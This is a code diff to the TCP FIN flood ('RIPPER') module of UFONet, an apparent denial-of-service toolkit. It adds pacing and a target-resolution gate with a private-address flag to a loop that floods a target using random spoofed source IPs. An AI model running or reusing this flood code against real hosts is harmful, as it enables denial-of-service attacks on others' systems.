@@ -9,6 +9,7 @@ You should have received a copy of the GNU General Public License along
 with UFONet; if not, write to the Free Software Foundation, Inc., 51
 Franklin St, Fifth Floor, Boston, MA  02110-1301  USA
 """
+from core.mods._attack_common import AttackConfig, AttackError, resolve_target_ip
 from core._target import target_host_port
 import sys, random, socket
 from urllib.parse import urlparse
@@ -28,10 +29,12 @@ def randIP():
 def randInt():
     return random.randint(1, 65535)
 
-def ripperize(ip, sport, rounds):
+def ripperize(ip, sport, rounds, cfg=None):
+    cfg = cfg if cfg is not None else AttackConfig()
     n=0
     try:
         for i in range(int(rounds)):
+            cfg.pace()
             n += 1
             try:
                 src_ip = randIP()
@@ -46,7 +49,8 @@ def ripperize(ip, sport, rounds):
         print("[Error] [AI] [RIPPER] Failing to engage... -> Is still target online? -> [Checking!]")
 
 class FINFLOOD(object):
-    def attacking(self, target, rounds):
+    def attacking(self, target, rounds, config=None):
+        cfg = config if config is not None else AttackConfig()
         print("[Info] [AI] TCP FIN flood (RIPPER) is ready to fire: [", rounds, "fluxes ]")
         target, port = target_host_port(target)
         if '/' in target:
@@ -58,17 +62,10 @@ class FINFLOOD(object):
             except Exception:
                 pass
         try:
-            ip = socket.gethostbyname(target)
-        except Exception:
-            try:
-                import dns.resolver
-                r = dns.resolver.Resolver()
-                from core._dns_pool import random_resolvers; r.nameservers = random_resolvers(2)
-                a = r.resolve(target, "A")
-                for rd in a:
-                    ip = str(rd)
-            except Exception:
-                ip = target
+            ip = resolve_target_ip(target, allow_private=cfg.allow_private)
+        except AttackError as _gate:
+            print("[Error] [AI] [RIPPER] " + str(_gate))
+            return
         if ip == "127.0.0.1" or ip == "localhost":
             print("[Info] [AI] [RIPPER] Targeting 'localhost' -> [OK!]\n")
-        ripperize(ip, port, rounds)
+        ripperize(ip, port, rounds, cfg)
